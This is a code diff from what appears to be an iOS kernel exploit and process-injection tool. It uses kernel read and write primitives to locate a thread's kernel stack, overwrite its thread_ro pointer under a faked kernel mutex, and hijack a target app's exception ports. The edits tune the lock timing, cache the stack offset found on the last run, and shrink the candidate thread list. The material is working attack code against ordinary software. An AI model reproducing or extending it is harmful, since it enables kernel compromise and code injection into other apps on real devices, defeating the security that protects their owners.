@@ -261,8 +261,10 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     uint64_t H = own_thread(t, NULL);        // (its kernel stack exists only while it sits in the call: read later)
     if (!H) { a.go = -1; L(@"[INJ] helper kernel thread not found"); return -1; }
     if (dm_set(g_Octid, 0)) { a.go = -1; return -1; }
+    // (A kernel read opens a file, and that takes the task lock: the danger above cannot be ruled out, only kept short.
+    // It froze a whole iPhone on 31 Dec 2026, when powerexceptionsd asked for this app's CPU time in that moment.)
     a.go = 1; double t0 = CFAbsoluteTimeGetCurrent(); int blocked = 0;
-    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && m.tsid) { blocked = 1; break; } usleep(50000); }
+    while (CFAbsoluteTimeGetCurrent() - t0 < 8 && !a.done) { if (dm_read(&m)) break; if (m.lo == (g_Octid | 0x40000000u) && m.tsid) { blocked = 1; break; } usleep(3000); }
     if (!blocked) {     // undo the fake lock if the helper is not waiting on it
         L(@"[INJ] helper did not block (done %d kr 0x%x state %x)", a.done, a.kr, m.lo); if (a.done && m.lo == g_Octid) dm_set(0, 0); return -1; }
     // from here on the helper sleeps on the fake lock: whatever happens, the release below must run
@@ -273,7 +275,8 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     // The frame: the dummy's thread_ro, the mask two words on, the dummy thread and the helper thread at +7 and +8.
     // On most kernels the helper thread also stands three words before it; 27.0.1 on A16 keeps something else there,
     // so that word decides only when the four others match in more than one place.
-    int lowest = 0x4000;
+    int lowest = 0x4000; static int seen;       // the same call sleeps at the same depth: where the last one was found is read first
+    if (!e && seen && !kr(ks + seen - 0x18, pg + seen - 0x18, 0x60)) { uint64_t *q = (uint64_t *)(pg + seen); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + seen; }
     for (int at = 0x4000 - 0x200; !e && at >= 0 && !slot; at -= 0x200) { if (kr(ks + at, pg + at, 0x200)) break; lowest = at;
         for (int o = lowest + 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
             if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + o; } }
@@ -289,7 +292,9 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     if (!e) e = kw("stack thread_ro", slot, tro);
     // release: owner 0 + NEEDS_WAKEUP, then a real lock/unlock by this thread (the registered inheritor) wakes the helper
     if (dm_set(0x40000000u, tsid)) { L(@"[INJ] could not release the dummy mutex - helper stays blocked"); return -1; }
+    if (slot) seen = (int)(slot - ks);
     kern_return_t k = thread_set_exception_ports(g_dport, 0, port, behavior, ARM_THREAD_STATE64);
+    L(@"[INJ] the lock was held for %.2f s", CFAbsoluteTimeGetCurrent() - t0);
     for (int i = 0; i < 100 && !a.done; i++) usleep(50000);
     CHECK(k == KERN_SUCCESS && a.done && a.kr == KERN_SUCCESS, "swap call results %d / done %d kr 0x%x", k, a.done, a.kr);
     if (dm_read(&m) || m.lo || m.tsid) L(@"[INJ] warning: dummy mutex left as %x / %x", m.lo, m.tsid);
@@ -612,7 +617,7 @@ static int bootstrap_main(void) {
             int score = !usable[i] || usable[i] != 2 ? 0 : strstr(name, ".ui") ? 5 : strstr(name, "raster") ? 4 : strstr(name, "eventfetch") ? 3 : strstr(name, "flutter") ? 2 : 1;
             L(@"[INJ]   thread %d \"%s\" usable %d score %d", i, name, usable[i], score);
             if (score > best) { best = score; X = ths[i]; X_tro = tros[i]; }
-            if (score && g_ncand < 7) { g_candX[g_ncand] = ths[i]; g_candT[g_ncand++] = tros[i]; } }
+            if (score && g_ncand < 3) { g_candX[g_ncand] = ths[i]; g_candT[g_ncand++] = tros[i]; } }
         CHECK(X, "no thread of the target can take the single AST write right now - close and reopen the target, then try again"); }
     const int s0 = g_live ? 0 : 1;
     for (int i = s0; i < nth && !X && (!g_target || g_live); i++) if (usable[i] && kr(ths[i] + 0x80, snap[i], WIN)) return -1;
